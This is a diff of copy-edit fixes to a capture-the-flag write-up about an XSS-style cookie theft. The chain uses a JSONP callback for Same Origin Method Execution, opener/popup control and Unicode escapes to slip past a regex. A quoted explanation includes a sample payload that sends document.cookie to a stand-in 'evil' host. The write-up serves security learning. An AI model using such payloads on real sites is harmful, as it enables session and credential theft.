@@ -10,7 +10,7 @@ TL;DR: this is a Same Origin Method Execution that abuses a JSONP endpoint as a 
 
 ![[Pasted image 20261203091213.png]]
 
-The first page we see is basically like a blog editor where you can put a title, a date, and a text-area that takes raw HTML. The unique thing here is we get to pick the CSP we want
+The first page we see is basically like a blog editor where you can put a title, date, and a text-area that takes raw HTML. The unique thing here is we get to pick the CSP we want
 
 ![[Pasted image 20261203094013.png]]
 
@@ -36,7 +36,7 @@ OK so I remember: besides the chall source, the author also gives us the bot con
 
 ![[Pasted image 20261203113959.png]]
 
-Confirmed: the bot is the one carrying the flag. It'll visit any http/https URL we give it. And the most interesting part is `httpOnly: false` so if we can get code execution on that origin and read `document.cookie`, we WIN.
+Confirmed: the bot is the one carrying the flag. It'll visit any http/https URL we give it. And the most interesting part is `httpOnly: false`, so if we can get code execution on that origin and read `document.cookie`, we WIN.
 
 OK, so the bot can pick `unsafe-inline` & visit any http/https URL. But even if the bot visits our server, we can't:
 
@@ -100,11 +100,11 @@ OK, now it's time to hunt for a gadget. Later, when we post the raw HTML, the wa
 > // → the showTweets we defined runs, tweets = [{ text: "hello" }]
 > ```
 >
->  the example above can be exploited. Let's trace it: our blog (`myblog.com`) defines which function it wants to use, and the API takes that name and passes the data into it as the argument.
+>  The example above can be exploited. Let's trace it: our blog (`myblog.com`) defines which function it wants to use, and the API takes that name and passes the data into it as the argument.
 >
 > But if `api.twitter.com` is compromised, the attacker can slip in `showTweets(); fetch('//evil/?' + document.cookie)` instead. Why does that work? Because that's what SOP allows you're allowed to load code from anywhere; it just won't let you read the response.
 >
-> Since the response is loaded and executed as code, and we have no way to control it, that's exactly why JSONP got deprecated replaced by CORS, which uses an allowlist header: the server declares who may read the response, so it never has to return JS
+> Since the response is loaded and executed as code, and we have no way to control it, that’s exactly why JSONP got deprecated and replaced by CORS, which uses an allowlist header: the server declares who may read the response, so it never has to return JS
 
 ![[Pasted image 20261203211412.png]]
 
@@ -174,7 +174,7 @@ let me define a few terms I'll use a lot while explaining, so it's easier to fol
 
 ![[Pasted image 20261204152222.png]]
 
-> [!note]- Why the popup still can drive the opener after the redirect?
+> [!note]- Why can the popup still drive the opener after the redirect?
 > When we call `window.open()`, we're asking the browser to create a new browsing context, and the relationship between opener and popup lives at the tab level. As long as that tab isn't destroyed, the relationship stays.
 >
 > There's a second thing: the handle. The opener has a handle it can use to control the popup, and that one lives in the JS heap. The JS heap belongs to a document, so a redirect wipes it.
@@ -185,7 +185,7 @@ let me define a few terms I'll use a lot while explaining, so it's easier to fol
 >
 > Back to our case: here the opener is the one that gets redirected, and that's fine, we just have to drive it from the popup
 
-Let's do a bit of recall: why did we need SOME at all? Because our JSONP can only loads from `/render/:id`, and the page rendered there is `post.ejs`. The callback that JSONP needs has to be a live document, and before this we were stuck, since the only live document was `post.ejs`, and there's nothing to trigger there: no button we can click, no feature that does anything.
+Let's do a bit of recall: why did we need SOME at all? Because our JSONP can only load from `/render/:id`, and the page rendered there is `post.ejs`. The callback that JSONP needs has to be a live document, and before this we were stuck, since the only live document was `post.ejs`, and there's nothing to trigger there: no button we can click, no feature that does anything.
 
 Now, with the opener-popup relation, we can open `/render/:id` in the popup, so the JSONP runs there, and let the opener load a same-origin page that actually has the gadget we can use.
 
@@ -415,7 +415,7 @@ The interesting part is why we still escape the payload when the regex is alread
 
 Some characters in the script we want to inject still match the mutated regex: `o`, `b`, `j`, `e`, `c`, `t`, a space, and a capital `O`. `location` has `o`, `c`, `t`; `document` has `o`, `c`, `t`, `e`;
 
-So we need a way to make the payload get past the regex while JS still understands it once the script runs. The answer is unicode escapes, which JS decodes back for us. You can google it if you want to go deeper.
+So we need a way to make the payload get past the regex while JS still understands it once the script runs. The answer is Unicode escapes, which JS decodes back for us. You can google it if you want to go deeper.
 
 ### FLAAGGG
 
@@ -432,7 +432,7 @@ Chain all three steps together and you'll get the flag
 This challenge was really good, I enjoyed it so much that it turned into a writeup this long. Thanks @jor1an for the chall. Hopefully this writeup is easy to follow, and if you spot anything technically wrong, please tell me, I'd be happy to know
 
 
-see you on the next writeup.
+See you on the next writeup.
 
 
 
